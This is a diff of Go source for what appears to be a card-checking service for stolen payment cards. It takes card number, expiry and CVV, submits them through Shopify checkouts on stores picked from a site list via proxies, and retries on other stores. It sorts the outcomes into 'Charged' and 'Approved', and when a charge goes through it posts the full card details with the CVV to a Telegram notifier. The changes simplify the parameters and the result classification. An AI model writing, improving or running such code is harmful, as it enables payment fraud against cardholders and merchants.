@@ -3419,16 +3294,16 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                                                 fbc := fmt.Sprintf("%v", fbem["code"])
                                                                                 fblm := fmt.Sprintf("%v", fbem["localizedMessage"])
                                                                                 if fbc != "" && fbc != "<nil>" {
-                                                                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(fbc)), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(fbc)), gateway, totalPrice, currency}
                                                                                 }
-                                                                                return CheckResult{false, sanitizeMsg(extractCleanResponse(fblm)), gateway, totalPrice, currency, ""}
+                                                                                return CheckResult{false, sanitizeMsg(extractCleanResponse(fblm)), gateway, totalPrice, currency}
                                                                         }
                                                                 }
                                                         }
                                                 }
                                         }
                                 }
-                                return CheckResult{false, "DELIVERY_ADDRESS", gateway, totalPrice, currency, ""}
+                                return CheckResult{false, "DELIVERY_ADDRESS", gateway, totalPrice, currency}
                         }
 
                         // â”€â”€ Retry 4: VALIDATION_CUSTOM â€” re-vault card then re-submit â”€â”€â”€â”€â”€â”€â”€
@@ -3501,7 +3376,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                 if rvt2 == "SubmitSuccess" || rvt2 == "SubmitAlreadyAccepted" || rvt2 == "SubmittedForCompletion" || rvt2 == "SubmitSuccessWithReceipt" {
                                                         return evalRetrySubmit(rvr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
                                                 } else if rvt2 == "SubmitFailed" {
-                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", rvr["reason"])), gateway, totalPrice, currency, ""}
+                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", rvr["reason"])), gateway, totalPrice, currency}
                                                 } else if rvt2 == "SubmitRejected" {
                                                         rverrs := navSlice(rvr, "errors")
                                                                 if len(rverrs) > 0 {
@@ -3510,13 +3385,13 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                                                 rvlm := fmt.Sprintf("%v", rvem["localizedMessage"])
                                                                                 rvnlm := fmt.Sprintf("%v", rvem["nonLocalizedMessage"])
                                                                                 if rvc != "" && rvc != "<nil>" && rvc != "VALIDATION_CUSTOM" {
-                                                                                        return CheckResult{false, extractCleanResponse(rvc), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{false, extractCleanResponse(rvc), gateway, totalPrice, currency}
                                                                                 }
                                                                                 if rvlm != "" && rvlm != "<nil>" {
-                                                                                        return CheckResult{false, extractCleanResponse(rvlm), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{false, extractCleanResponse(rvlm), gateway, totalPrice, currency}
                                                                                 }
                                                                                 if rvnlm != "" && rvnlm != "<nil>" {
-                                                                                        return CheckResult{false, extractCleanResponse(rvnlm), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{false, extractCleanResponse(rvnlm), gateway, totalPrice, currency}
                                                                                 }
                                                                         }
                                                                 }
@@ -3524,7 +3399,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                 }
                                         }
                                 }
-                                return CheckResult{false, "VALIDATION_CUSTOM", gateway, totalPrice, currency, ""}
+                                return CheckResult{false, "VALIDATION_CUSTOM", gateway, totalPrice, currency}
                         }
 
                         // â”€â”€ Retry 5: new tax must be accepted â€” re-submit with updated tax amount â”€â”€
@@ -3571,7 +3446,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                 if txt3 == "SubmitSuccess" || txt3 == "SubmitAlreadyAccepted" || txt3 == "SubmittedForCompletion" || txt3 == "SubmitSuccessWithReceipt" {
                                                         return evalRetrySubmit(txr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
                                                 } else if txt3 == "SubmitFailed" {
-                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", txr["reason"])), gateway, totalPrice, currency, ""}
+                                                        return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", txr["reason"])), gateway, totalPrice, currency}
                                                 } else if txt3 == "SubmitRejected" {
                                                         txerrs := navSlice(txr, "errors")
                                                                 if len(txerrs) > 0 {
@@ -3579,16 +3454,16 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                                                 txc := fmt.Sprintf("%v", txem["code"])
                                                                                 txlm := fmt.Sprintf("%v", txem["localizedMessage"])
                                                                                 if txc != "" && txc != "<nil>" {
-                                                                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(txc)), gateway, totalPrice, currency, ""}
+                                                                                        return CheckResult{false, sanitizeMsg(extractCleanResponse(txc)), gateway, totalPrice, currency}
                                                                                 }
-                                                                                return CheckResult{false, sanitizeMsg(extractCleanResponse(txlm)), gateway, totalPrice, currency, ""}
+                                                                                return CheckResult{false, sanitizeMsg(extractCleanResponse(txlm)), gateway, totalPrice, currency}
                                                                         }
                                                                 }
                                                         }
                                                 }
                                         }
                                 }
-                                return CheckResult{false, "TAX_NEW_TAX_MUST_BE_ACCEPTED", gateway, totalPrice, currency, ""}
+                                return CheckResult{false, "TAX_NEW_TAX_MUST_BE_ACCEPTED", gateway, totalPrice, currency}
                         }
 
                         // -- REQUIRED_ARTIFACTS_UNAVAILABLE: retry once, then fallback to physical product
@@ -3617,7 +3492,7 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                                                 return processCardFull(cc, mes, ano, cvv, siteURL, physProd, proxyStr, true)
                                         }
                                 }
-                                return CheckResult{false, "No delivery available (site ships locally only)", gateway, totalPrice, currency, ""}
+                                return CheckResult{false, "No delivery available (site ships locally only)", gateway, totalPrice, currency}
                         }
 
                         // collect first non-delivery, non-price code for final return
@@ -3630,18 +3505,18 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
                         }
                 }
                 if firstCode != "" {
-                        return CheckResult{false, sanitizeMsg(extractCleanResponse(firstCode)), gateway, totalPrice, currency, ""}
+                        return CheckResult{false, sanitizeMsg(extractCleanResponse(firstCode)), gateway, totalPrice, currency}
                 }
                 if firstMsg != "" {
-                        return CheckResult{false, sanitizeMsg(extractCleanResponse(firstMsg)), gateway, totalPrice, currency, ""}
+                        return CheckResult{false, sanitizeMsg(extractCleanResponse(firstMsg)), gateway, totalPrice, currency}
                 }
-                return CheckResult{false, sanitizeMsg(extractCleanResponse(submitText)), gateway, totalPrice, currency, ""}
+                return CheckResult{false, sanitizeMsg(extractCleanResponse(submitText)), gateway, totalPrice, currency}
 
         case "Throttled":
-                return CheckResult{false, "THROTTLED", gateway, totalPrice, currency, ""}
+                return CheckResult{false, "THROTTLED", gateway, totalPrice, currency}
 
         default:
-                return CheckResult{false, extractCleanResponse(submitText), gateway, totalPrice, currency, ""}
+                return CheckResult{false, extractCleanResponse(submitText), gateway, totalPrice, currency}
         }
 }
 
@@ -3815,7 +3690,7 @@ func jsonResp(w http.ResponseWriter, code int, v interface{}) {
 }
 
 // buildResult assembles the JSON-ready map from a CheckResult.
-func buildResult(ccRaw string, res CheckResult, elapsed, site, proxy string) map[string]string {
+func buildResult(ccRaw string, res CheckResult, elapsed, site string) map[string]string {
 	priceStr := res.Price
 	if priceStr == "" || priceStr == "0.00" {
 		priceStr = "?"
@@ -3828,26 +3703,18 @@ func buildResult(ccRaw string, res CheckResult, elapsed, site, proxy string) map
 	if gateStr == "" {
 		gateStr = "Shopify Payments"
 	}
-
-	// ── Strict charge classification ──────────────────────────────────────
-	// Mark Charged=True ONLY when money actually moved:
-	//   1. The response is an order-placed / thank-you type, AND
-	//   2. The charge amount is greater than zero, AND
-	//   3. The raw Shopify response body contains NO auth-only / verification
-	//      keyword (AUTHORIZED, 3DS_SUCCESS, VERIFIED, SETUP_INTENT, ...).
-	// Auth-only flows keep Charged=False and are instead reported as Approved.
-	amount, _ := strconv.ParseFloat(res.Price, 64)
-	orderPlaced := res.Response == "ORDER_PLACED" || res.Response == "THANK_YOU"
 	isCharged := "False"
 	isApproved := "False"
-	if orderPlaced && amount > 0 && !hasAuthOnlyKeyword(res.RawBody) {
+	if res.Response == "ORDER_PLACED" {
 		isCharged = "True"
-	} else if res.Success || approvedResponses[res.Response] {
-		// Bank was reached (FailedReceipt, ActionRequiredReceipt, etc.) but
-		// nothing was captured -> card is live/approved, not charged.
+	} else if res.Success {
+		// Bank was reached (FailedReceipt, ActionRequiredReceipt, messageUntranslated, etc.)
+		// res.Success=true means Python returned True as first value = card is live
 		isApproved = "True"
 	}
-
+	if approvedResponses[res.Response] {
+		isApproved = "True"
+	}
 	displayResponse := res.Response
 	if isCaptchaRequired(displayResponse) || genericCodes[strings.ToUpper(strings.TrimSpace(displayResponse))] {
 		displayResponse = "CARD_DECLINED"
@@ -3855,30 +3722,14 @@ func buildResult(ccRaw string, res CheckResult, elapsed, site, proxy string) map
 	// Normalize the actually-used site to a clean origin so the bot displays
 	// the real store the charge went through, never a stale /cart/X:Y link.
 	siteStr := cleanOrigin(site)
-
-	// Legacy Status flag: "true" when the check produced a definitive result.
-	status := "false"
-	if res.Success || isApproved == "True" || isCharged == "True" {
-		status = "true"
-	}
-	// Proxy liveness: Live when a proxy was supplied for the check, Dead otherwise.
-	proxyLive := "Dead"
-	if proxy != "" {
-		proxyLive = "Live"
-	}
-
 	return map[string]string{
 		"Response": displayResponse,
 		"CC":       ccRaw,
-		"Price":    priceStr,
-		"Currency": currStr,
+		"Price":    priceStr + " " + currStr,
 		"Gate":     gateStr,
-		"Gateway":  gateStr,
 		"Site":     siteStr,
 		"Charged":  isCharged,
 		"Approved": isApproved,
-		"Status":   status,
-		"Proxy":    proxyLive,
 		"Time":     elapsed,
 	}
 }
@@ -3899,25 +3750,11 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
         defer activeWorkers.Add(-1)
 
         rawQS := r.URL.RawQuery
-        var ccRaw, proxyStr, siteParam, productID, variantID string
+        var ccRaw, proxyStr string
         for _, part := range strings.Split(rawQS, "&") {
-                if strings.HasPrefix(part, "site=") {
-                        siteParam, _ = url.QueryUnescape(part[len("site="):])
-                        continue
-                }
-                if strings.HasPrefix(part, "product=") {
-                        productID, _ = url.QueryUnescape(part[len("product="):])
-                        continue
-                }
-                if strings.HasPrefix(part, "variant=") {
-                        variantID, _ = url.QueryUnescape(part[len("variant="):])
-                        continue
-                }
                 if strings.HasPrefix(part, "proxy=") {
                         proxyStr, _ = url.QueryUnescape(part[len("proxy="):])
-                        continue
-                }
-                if ccRaw == "" {
+                } else if ccRaw == "" {
                         decoded, _ := url.QueryUnescape(part)
                         decoded = strings.TrimSpace(decoded)
                         // Strip any key= prefix: "cc=1234|12|25|999" -> "1234|12|25|999"
@@ -3943,16 +3780,11 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
                 return
         }
 
-        // site= takes priority; fall back to a random site from sites.txt.
-        site := siteParam
-        if site == "" {
-                site = pickSite()
-        }
+        site := pickSite()
         if site == "" {
                 jsonResp(w, 503, map[string]string{"error": "No sites loaded"})
                 return
         }
-        site = cleanOrigin(site)
 
         // ── Overall card deadline: 50s ────────────────────────────────────────────
         // Bot VPS timeout = 75s. We abort at 50s so Go returns a clean 504 response
@@ -3976,20 +3808,7 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
                                 }
                                 log.Printf("[retry] attempt=%d site=%s reason=%q", attempt, usedSite, res.Response)
                         }
-                        if variantID != "" {
-                                // Bot pre-fetched a product/variant — use it directly
-                                // (skip fetchProducts). productID is carried for reference.
-                                prodOverride := &ProductResult{
-                                        Site:             usedSite,
-                                        ProductID:        productID,
-                                        Price:            "",
-                                        VariantID:        variantID,
-                                        RequiresShipping: true,
-                                }
-                                res = processCardFull(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, usedSite, prodOverride, proxyStr, false)
-                        } else {
-                                res = processCard(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, usedSite, proxyStr)
-                        }
+                        res = processCard(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, usedSite, proxyStr)
                         if !isRetryableResult(res.Response) {
                                 break
                         }
@@ -4001,7 +3820,7 @@ func handleCheck(w http.ResponseWriter, r *http.Request) {
         select {
         case cr := <-done:
                 elapsed := fmt.Sprintf("%.1fs", time.Since(t0).Seconds())
-		result := buildResult(ccRaw, cr.res, elapsed, cr.site, proxyStr)
+		result := buildResult(ccRaw, cr.res, elapsed, cr.site)
                 if result["Charged"] == "True" {
                         bin := binLookup(parsed.CC[:6])
                         tgNotifyCharged(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, result["Gate"], cr.res.Price, cr.res.Currency, cr.site, bin)
@@ -4068,9 +3887,6 @@ func handleBatch(w http.ResponseWriter, r *http.Request) {
                 return
         }
         proxyStr, _ := url.QueryUnescape(r.URL.Query().Get("proxy"))
-        siteParam := cleanOrigin(r.URL.Query().Get("site"))
-        productID := r.URL.Query().Get("product")
-        variantID := r.URL.Query().Get("variant")
         r.Body = http.MaxBytesReader(w, r.Body, 64<<20)
         body, err := io.ReadAll(r.Body)
         if err != nil {
@@ -4119,10 +3935,7 @@ func handleBatch(w http.ResponseWriter, r *http.Request) {
                                 results <- b
                                 return
                         }
-                        site := siteParam
-                        if site == "" {
-                                site = pickSite()
-                        }
+                        site := pickSite()
                         if site == "" {
                                 b, _ := json.Marshal(map[string]string{"CC": ccLine, "error": "No sites"})
                                 results <- b
@@ -4132,37 +3945,20 @@ func handleBatch(w http.ResponseWriter, r *http.Request) {
                         t0 := time.Now()
                         usedSiteBatch := site
                         var res CheckResult
-                        var prodOverride *ProductResult
-                        if variantID != "" {
-                                prodOverride = &ProductResult{
-                                        Site:             usedSiteBatch,
-                                        ProductID:        productID,
-                                        Price:            "",
-                                        VariantID:        variantID,
-                                        RequiresShipping: true,
-                                }
-                        }
                         for attempt := 0; attempt <= maxRetries; attempt++ {
                                 if attempt > 0 {
                                         ns := pickSite()
                                         if ns != "" && ns != usedSiteBatch {
                                                 usedSiteBatch = ns
-                                                if prodOverride != nil {
-                                                        prodOverride.Site = usedSiteBatch
-                                                }
                                         }
                                 }
-                                if prodOverride != nil {
-                                        res = processCardFull(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, usedSiteBatch, prodOverride, proxyStr, false)
-                                } else {
-                                        res = processCard(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, usedSiteBatch, proxyStr)
-                                }
+                                res = processCard(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, usedSiteBatch, proxyStr)
                                 if !isRetryableResult(res.Response) {
                                         break
                                 }
                         }
                         elapsed := fmt.Sprintf("%.1fs", time.Since(t0).Seconds())
-                out := buildResult(ccLine, res, elapsed, usedSiteBatch, proxyStr)
+                out := buildResult(ccLine, res, elapsed, usedSiteBatch)
                         if out["Charged"] == "True" {
                                 bin := binLookup(parsed.CC[:6])
                                 tgNotifyCharged(parsed.CC, parsed.Mes, parsed.Ano, parsed.CVV, out["Gate"], res.Price, res.Currency, usedSiteBatch, bin)
